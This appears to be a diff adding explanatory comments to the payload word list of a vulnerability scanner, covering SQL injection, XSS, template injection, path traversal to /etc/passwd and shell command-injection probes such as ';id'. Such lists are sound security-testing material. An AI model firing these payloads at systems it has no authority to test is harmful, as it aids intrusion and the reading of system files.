@@ -1,30 +1,39 @@
+## Word list of scanner.py: one payload per line. Lines that start with "## " are comments.
+## Single quotes: an unprotected SQL query or script breaks and the answer changes.
 '
 "
 ''
 `
+## SQL conditions that are always true, or one true and one false.
 ' OR '1'='1
 ' OR 1=1-- -
 " OR "1"="1
 1' AND '1'='1
 1' AND '1'='2
+## SQL: one or two extra columns.
 ' UNION SELECT NULL-- -
 ' UNION SELECT NULL,NULL-- -
+## SQL waiting time (MySQL, PostgreSQL, SQL Server): look at the "time" column.
 1' AND SLEEP(3)-- -
 1'||pg_sleep(3)-- -
 1';WAITFOR DELAY '0:0:3'-- -
+## HTML and JavaScript: does the page show the text without encoding it?
 <script>alert(1)</script>
 "><script>alert(1)</script>
 '><script>alert(1)</script>
 <img src=x onerror=alert(1)>
 javascript:alert(1)
+## Templates: "49" in the answer means that the server calculated it.
 {{7*7}}
 ${7*7}
 <%= 7*7 %>
 #{7*7}
+## Files outside the web folder, and a zero byte.
 ../../../../../../etc/passwd
 ..\..\..\..\..\..\windows\win.ini
 ....//....//....//etc/passwd
 %00
+## Shell commands: only show the user name or wait three seconds.
 |id
 ;id
 `id`
